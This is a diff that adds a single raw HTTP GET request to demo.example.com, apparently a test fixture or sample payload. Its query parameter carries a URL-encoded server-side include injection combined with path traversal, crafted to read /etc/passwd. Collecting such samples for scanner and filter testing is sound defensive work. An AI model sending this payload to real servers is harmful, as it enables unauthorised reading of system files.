@@ -1,0 +1,4 @@
+GET /a?page='<!--%23include%20virtual%3D"/cgi-bin/../../etc/passwd"-->' HTTP/1.1
+Host: demo.example.com
+Connection: close
+
